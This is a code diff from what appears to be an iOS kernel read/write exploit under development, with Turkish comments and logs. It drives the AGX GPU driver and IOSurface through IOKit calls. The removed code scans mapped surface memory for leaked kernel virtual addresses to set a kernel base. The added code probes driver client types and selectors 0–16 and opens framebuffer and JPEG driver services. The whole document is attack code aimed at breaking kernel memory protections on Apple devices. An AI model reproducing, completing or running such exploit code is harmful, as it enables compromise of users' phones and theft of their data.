@@ -138,47 +138,10 @@ static io_service_t find_agx_service(const char **out_name) {
     return 0;
 }
 
-typedef enum {
-    FIELD_SET_NONE = 0,
-    FIELD_SET_04,
-    FIELD_SET_08_10,
-    FIELD_SET_20_30,
-    FIELD_SET_40_50
-} input_field_set_t;
-
-static void populate_agx_input_fields(uint8_t *in, uint32_t sid, input_field_set_t fset) {
-    *(uint32_t *)(in + 0x00) = 0x82;
-    *(uint32_t *)(in + 0x38) = sid;
-
-    switch (fset) {
-        case FIELD_SET_04:
-            *(uint32_t *)(in + 0x04) = 0x1;
-            *(uint32_t *)(in + 0x0c) = 0x1;
-            break;
-        case FIELD_SET_08_10:
-            *(uint64_t *)(in + 0x08) = 0x10000ULL;
-            *(uint64_t *)(in + 0x10) = 0x1ULL;
-            break;
-        case FIELD_SET_20_30:
-            *(uint64_t *)(in + 0x20) = 0x1ULL;
-            *(uint32_t *)(in + 0x30) = 0x1;
-            *(uint32_t *)(in + 0x34) = 0x1;
-            break;
-        case FIELD_SET_40_50:
-            *(uint64_t *)(in + 0x40) = 0x1ULL;
-            *(uint64_t *)(in + 0x50) = 0x10000ULL;
-            break;
-        case FIELD_SET_NONE:
-        default:
-            break;
-    }
-}
-
-static uint64_t agx_map_fields(uint32_t sid,
-                               input_field_set_t fset,
-                               io_connect_t *out_ac,
-                               uint64_t *out_span,
-                               kern_return_t *out_kr) {
+static uint64_t agx_map_sid(uint32_t sid,
+                            io_connect_t *out_ac,
+                            uint64_t *out_span,
+                            kern_return_t *out_kr) {
     if (out_ac) *out_ac = 0;
     if (out_span) *out_span = 0;
     if (out_kr) *out_kr = KERN_FAILURE;
@@ -204,7 +167,8 @@ static uint64_t agx_map_fields(uint32_t sid,
         return 0;
     }
 
-    populate_agx_input_fields(in, sid, fset);
+    *(uint32_t *)(in + 0x00) = 0x82;
+    *(uint32_t *)(in + 0x38) = sid;
 
     size_t osz = 0x1000;
     kr = IOConnectCallMethod(ac, 8, NULL, 0, in, 0x100, NULL, NULL, out_buf, &osz);
@@ -284,127 +248,117 @@ static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *ou
     }
 }
 
-static void scan_surface_window(id<MTLBuffer> buf,
-                                int64_t startDelta,
-                                int64_t endDelta,
-                                int64_t step,
-                                const char *tag,
-                                uint64_t gpuVa,
-                                uint32_t maxLoggedNonZero,
-                                uint64_t *outKvaCandidate) {
-    if (step <= 0 || startDelta >= endDelta) return;
+/* 1) 0x18020 ve 0x38000 civarındaki bit/bayt yapısını incele */
+static void inspect_bit_byte_neighborhood(id<MTLBuffer> buf,
+                                          int64_t centerDelta,
+                                          int64_t backSpan,
+                                          int64_t fwdSpan,
+                                          const char *tag) {
+    int64_t startD = centerDelta - backSpan;
+    int64_t endD = centerDelta + fwdSpan;
+    if (startD < 0) startD = 0;
 
-    uint64_t samples = 0;
-    uint64_t nonZeroSamples = 0;
-    uint32_t loggedNonZero = 0;
-    uint64_t firstNonZeroDelta = 0;
-    uint64_t firstNonZeroVal = 0;
-    uint64_t lastNonZeroDelta = 0;
-    uint64_t lastNonZeroVal = 0;
-
-    for (int64_t delta = startDelta; delta < endDelta; delta += step) {
+    for (int64_t d = startD; d <= endD; d += 8) {
         bool ok = false;
-        uint64_t val = raw_gpu_read64_on_buf(buf, delta, &ok);
-        if (!ok) {
-            observer_log(@"[%s] GPU okuma durdu (delta=0x%llx samples=%llu nonZero=%llu)",
-                         tag, delta, samples, nonZeroSamples);
-            break;
-        }
-        samples++;
+        uint64_t v = raw_gpu_read64_on_buf(buf, d, &ok);
+        if (!ok) break;
+        if (v == 0) continue;
 
-        uint64_t untagged = val | 0xFFFF000000000000ULL;
+        uint8_t b[8];
+        memcpy(b, &v, sizeof(b));
+        uint32_t lo32 = (uint32_t)(v & 0xFFFFFFFFULL);
+        uint32_t hi32 = (uint32_t)(v >> 32);
 
-        if (val != 0) {
-            if (nonZeroSamples == 0) {
-                firstNonZeroDelta = (uint64_t)delta;
-                firstNonZeroVal = val;
-            }
-            lastNonZeroDelta = (uint64_t)delta;
-            lastNonZeroVal = val;
-            nonZeroSamples++;
-
-            if (loggedNonZero < maxLoggedNonZero) {
-                loggedNonZero++;
-                uint32_t lo32 = (uint32_t)(val & 0xFFFFFFFFULL);
-                uint32_t hi32 = (uint32_t)(val >> 32);
-                int64_t dBase = (int64_t)val - (int64_t)gpuVa;
-                observer_log(@"[%s] NonZero[%u/%llu] delta=0x%llx val=0x%llx lo32=0x%x hi32=0x%x dBase=0x%llx",
-                             tag, loggedNonZero, nonZeroSamples,
-                             (uint64_t)delta, val, lo32, hi32,
-                             (unsigned long long)dBase);
-            }
-        }
-
-        if (outKvaCandidate && *outKvaCandidate == 0 &&
-            (val & 0xFF00000000000000ULL) != 0 &&
-            (untagged >= 0xFFFFFFE000000000ULL) &&
-            (untagged < 0xFFFFFFFFFFFF0000ULL) &&
-            ((untagged & 0x7ULL) == 0)) {
-            uint64_t cand = untagged - (uint64_t)delta;
-            observer_log(@"[%s] KVA adayı yakalandı! (gpuVa=0x%llx) delta=0x%llx val=0x%llx untagged=0x%llx base=0x%llx",
-                         tag, gpuVa, delta, val, untagged, cand);
-            *outKvaCandidate = cand;
-        }
-    }
-
-    if (nonZeroSamples > 0) {
-        observer_log(@"[%s] Tarama bitti (0x%llx..0x%llx step=0x%llx); samples=%llu nonZero=%llu logged=%u first=(0x%llx:0x%llx) last=(0x%llx:0x%llx)",
-                     tag, (uint64_t)startDelta, (uint64_t)endDelta, (uint64_t)step,
-                     samples, nonZeroSamples, loggedNonZero,
-                     firstNonZeroDelta, firstNonZeroVal,
-                     lastNonZeroDelta, lastNonZeroVal);
+        observer_log(@"[%s] d=0x%llx val=0x%016llx lo=0x%08x hi=0x%08x bytes=%02x.%02x.%02x.%02x.%02x.%02x.%02x.%02x",
+                     tag, (uint64_t)d, v, lo32, hi32,
+                     b[0], b[1], b[2], b[3], b[4], b[5], b[6], b[7]);
     }
 }
 
-typedef enum {
-    SEQ_DIRECT = 0,
-    SEQ_LOCK_UNLOCK,
-    SEQ_MTL_TEXTURE,
-    SEQ_MULTI_SID
-} trigger_seq_t;
+/* 2) AGX istemci tipleri (0..4) ve seçiciler (0..16) */
+static void probe_agx_clients_and_selectors(uint32_t sid) {
+    const char *svcName = "none";
+    for (uint32_t openType = 0; openType <= 4; openType++) {
+        io_service_t agx = find_agx_service(&svcName);
+        if (!agx) break;
 
-static void run_pre_trigger_sequence(io_connect_t conn,
-                                     IOSurfaceRef surf,
-                                     uint32_t sid,
-                                     trigger_seq_t seq) {
-    if (!surf || sid == 0) return;
+        io_connect_t ac = 0;
+        kern_return_t openKr = IOServiceOpen(agx, mach_task_self(), openType, &ac);
+        IOObjectRelease(agx);
+        if (openKr != KERN_SUCCESS || ac == 0) continue;
 
-    switch (seq) {
-        case SEQ_LOCK_UNLOCK: {
-            IOSurfaceIncrementUseCount(surf);
-            uint32_t lockState = 0;
-            IOSurfaceLock(surf, kIOSurfaceLockReadOnly, &lockState);
-            IOSurfaceUnlock(surf, kIOSurfaceLockReadOnly, &lockState);
-            IOSurfaceDecrementUseCount(surf);
-            break;
-        }
-        case SEQ_MTL_TEXTURE: {
-            if (!gDev || !gQueue) break;
-            MTLTextureDescriptor *td = [MTLTextureDescriptor texture2DDescriptorWithPixelFormat:MTLPixelFormatBGRA8Unorm
-                                                                                         width:64
-                                                                                        height:64
-                                                                                     mipmapped:NO];
-            td.usage = MTLTextureUsageShaderRead;
-            id<MTLTexture> tex = [gDev newTextureWithDescriptor:td iosurface:surf plane:0];
-            if (tex) {
-                id<MTLCommandBuffer> cb = [gQueue commandBuffer];
-                [cb commit];
-                [cb waitUntilCompleted];
+        uint32_t nonUnsuppCnt = 0;
+        uint32_t successCnt = 0;
+
+        for (uint32_t sel = 0; sel <= 16; sel++) {
+            uint8_t in[0x100];
+            uint8_t out[0x200];
+            memset(in, 0, sizeof(in));
+            memset(out, 0, sizeof(out));
+
+            *(uint32_t *)(in + 0x00) = 0x82;
+            *(uint32_t *)(in + 0x38) = sid;
+
+            uint64_t inSc[2] = { (uint64_t)sid, 0 };
+            uint64_t outSc[4] = { 0 };
+            uint32_t outScCnt = 4;
+            size_t outSz = sizeof(out);
+
+            kern_return_t kr = IOConnectCallMethod(ac, sel, inSc, 2, in, sizeof(in),
+                                                   outSc, &outScCnt, out, &outSz);
+            if (kr != kIOReturnUnsupported) {
+                nonUnsuppCnt++;
+                if (kr == KERN_SUCCESS) successCnt++;
+                uint64_t o0 = *(uint64_t *)(out + 0x00);
+                uint64_t o28 = *(uint64_t *)(out + 0x28);
+                if (nonUnsuppCnt <= 8) {
+                    observer_log(@"[AGXProbe] type=%u sel=%u kr=0x%x sc0=0x%llx o0=0x%llx o28=0x%llx",
+                                 openType, sel, kr, outSc[0], o0, o28);
+                }
             }
-            break;
         }
-        case SEQ_MULTI_SID: {
-            kern_return_t tmpKr = KERN_SUCCESS;
-            uint32_t extraSid = create_surface(conn, normal_xml(), &tmpKr);
-            if (extraSid != 0) {
-                IOSurfaceRef extraSurf = IOSurfaceLookup(extraSid);
-                if (extraSurf) CFRelease(extraSurf);
-            }
-            break;
+
+        if (nonUnsuppCnt > 0 || successCnt > 0) {
+            observer_log(@"[AGXProbeSummary] svc=%s type=%u nonUnsupp=%u success=%u",
+                         svcName, openType, nonUnsuppCnt, successCnt);
         }
-        case SEQ_DIRECT:
-        default:
-            break;
+        IOServiceClose(ac);
+    }
+}
+
+/* 3) Diğer IOKit yüzey ve bellek servisleri */
+static void probe_other_iokit_paths(uint32_t sid) {
+    const char *iokitClasses[] = {
+        "IOAccelerator",
+        "AppleJPEGDriver",
+        "IOMobileFramebuffer",
+        "IOMobileFramebufferAP"
+    };
+
+    for (size_t i = 0; i < sizeof(iokitClasses) / sizeof(iokitClasses[0]); i++) {
+        io_service_t s = IOServiceGetMatchingService(0, IOServiceMatching(iokitClasses[i]));
+        if (!s) continue;
+
+        io_connect_t c = 0;
+        kern_return_t openKr = IOServiceOpen(s, mach_task_self(), 0, &c);
+        IOObjectRelease(s);
+
+        if (openKr != KERN_SUCCESS || c == 0) {
+            observer_log(@"[IOKitPath] cls=%s openKr=0x%x", iokitClasses[i], openKr);
+            continue;
+        }
+
+        uint64_t inSc[1] = { (uint64_t)sid };
+        uint64_t outSc[2] = { 0 };
+        uint32_t outScCnt = 2;
+        uint8_t outSt[0x80] = { 0 };
+        size_t outStSz = sizeof(outSt);
+
+        kern_return_t kr0 = IOConnectCallMethod(c, 0, inSc, 1, &sid, sizeof(sid),
+                                                outSc, &outScCnt, outSt, &outStSz);
+        observer_log(@"[IOKitPath] cls=%s open=ok sel0_kr=0x%x sc0=0x%llx st0=0x%llx",
+                     iokitClasses[i], kr0, outSc[0], *(uint64_t *)(outSt + 0x00));
+        IOServiceClose(c);
     }
 }
 
@@ -454,95 +408,49 @@ int krw_init(void) {
         return KRW_ERR_METAL;
     }
 
-    typedef struct {
-        const char *label;
-        input_field_set_t fset;
-        trigger_seq_t seq;
-    } combo_case_t;
-
-    const combo_case_t cases[] = {
-        { "F0_base_direct",  FIELD_SET_NONE,  SEQ_DIRECT      },
-        { "F1_off04",        FIELD_SET_04,    SEQ_DIRECT      },
-        { "F2_off08_10",     FIELD_SET_08_10, SEQ_DIRECT      },
-        { "F3_off20_30",     FIELD_SET_20_30, SEQ_DIRECT      },
-        { "F4_off40_50",     FIELD_SET_40_50, SEQ_DIRECT      },
-        { "Q1_lock_unlock",  FIELD_SET_NONE,  SEQ_LOCK_UNLOCK },
-        { "Q2_mtl_texture",  FIELD_SET_NONE,  SEQ_MTL_TEXTURE },
-        { "Q3_multi_sid",    FIELD_SET_NONE,  SEQ_MULTI_SID   },
-    };
-
-    uint64_t observedKva = 0;
-
-    for (size_t i = 0; i < sizeof(cases) / sizeof(cases[0]); i++) {
-        kern_return_t pKr = KERN_SUCCESS;
-        uint32_t sid = create_surface(gConn, build_base_xml(), &pKr);
-        if (sid == 0) {
-            observer_log(@"%s -> sid=0 kr=0x%x", cases[i].label, pKr);
-            continue;
-        }
-
-        IOSurfaceRef surf = IOSurfaceLookup(sid);
-        if (!surf) {
-            observer_log(@"%s sid=%u IOSurfaceLookup başarısız.", cases[i].label, sid);
-            continue;
-        }
-
-        run_pre_trigger_sequence(gConn, surf, sid, cases[i].seq);
-
-        void *base = IOSurfaceGetBaseAddress(surf);
-        size_t alloc = IOSurfaceGetAllocSize(surf);
-        if (!base || alloc < 0x10000) {
-            observer_log(@"%s sid=%u geçersiz base/alloc (%p / 0x%zx)", cases[i].label, sid, base, alloc);
-            CFRelease(surf);
-            continue;
-        }
-
-        id<MTLBuffer> buf = [gDev newBufferWithBytesNoCopy:base
-                                                   length:alloc
-                                                  options:MTLResourceStorageModeShared
-                                              deallocator:nil];
-        if (!buf) {
-            observer_log(@"%s sid=%u MTLBuffer oluşturulamadı.", cases[i].label, sid);
-            CFRelease(surf);
-            continue;
-        }
-
-        io_connect_t ac = 0;
-        uint64_t span = 0;
-        kern_return_t mapKr = KERN_FAILURE;
-        uint64_t ga = agx_map_fields(sid, cases[i].fset, &ac, &span, &mapKr);
-        observer_log(@"%s sid=%u (fset=%d seq=%d) -> ga=0x%llx span=0x%llx mapKr=0x%x",
-                     cases[i].label, sid, (int)cases[i].fset, (int)cases[i].seq,
-                     ga, span, mapKr);
-
-        if (ga != 0 && ac != 0) {
-            char t18[32], t38[32];
-            snprintf(t18, sizeof(t18), "%s:win18k", cases[i].label);
-            snprintf(t38, sizeof(t38), "%s:win38k", cases[i].label);
-
-            scan_surface_window(buf, 0x18000, 0x180c0, 0x8, t18, ga, 12, &observedKva);
-            scan_surface_window(buf, 0x37fe0, 0x38040, 0x8, t38, ga, 12, &observedKva);
-
-            if (gSurf) CFRelease(gSurf);
-            if (gAgxConn) IOServiceClose(gAgxConn);
-            gSurf = surf;
-            gF1Sid = sid;
-            gF1Buf = buf;
-            gAgxConn = ac;
-            gRawGpuVa = ga;
-            gAgxSpan = span;
-            gAgxVa = ga;
-
-            if (verify_kernel_va_range(observedKva)) {
-                gKernelBase = observedKva;
-                gAgxVa = observedKva;
-                return KRW_SUCCESS;
-            }
-        } else {
-            if (ac) IOServiceClose(ac);
-            CFRelease(surf);
-        }
+    uint32_t sid = create_surface(gConn, build_base_xml(), &surfKr);
+    if (!sid) {
+        observer_log(@"Analiz yüzeyi oluşturulamadı: kr=0x%x", surfKr);
+        return KRW_ERR_SURFACE_CREATE;
     }
+
+    IOSurfaceRef surf = IOSurfaceLookup(sid);
+    if (!surf) {
+        observer_log(@"IOSurfaceLookup(%u) başarısız.", sid);
+        return KRW_ERR_SURFACE_CREATE;
+    }
+
+    void *base = IOSurfaceGetBaseAddress(surf);
+    size_t alloc = IOSurfaceGetAllocSize(surf);
+    id<MTLBuffer> buf = [gDev newBufferWithBytesNoCopy:base
+                                               length:alloc
+                                              options:MTLResourceStorageModeShared
+                                          deallocator:nil];
+
+    io_connect_t ac = 0;
+    uint64_t span = 0;
+    kern_return_t mapKr = KERN_FAILURE;
+    uint64_t ga = agx_map_sid(sid, &ac, &span, &mapKr);
+    observer_log(@"Analiz yüzeyi sid=%u alloc=0x%zx -> ga=0x%llx span=0x%llx mapKr=0x%x",
+                 sid, alloc, ga, span, mapKr);
+
+    if (ga != 0 && ac != 0 && buf != nil) {
+        inspect_bit_byte_neighborhood(buf, 0x18020, 0x10, 0x90, "BitByte18k");
+        inspect_bit_byte_neighborhood(buf, 0x38000, 0x10, 0x30, "BitByte38k");
+    }
+
+    probe_agx_clients_and_selectors(sid);
+    probe_other_iokit_paths(sid);
+
+    if (gSurf) CFRelease(gSurf);
+    if (gAgxConn) IOServiceClose(gAgxConn);
+    gSurf = surf;
+    gF1Sid = sid;
+    gF1Buf = buf;
+    gAgxConn = ac;
+    gRawGpuVa = ga;
+    gAgxSpan = span;
+    gAgxVa = ga;
 
     return KRW_ERR_NO_KVA_LEAK;
 }
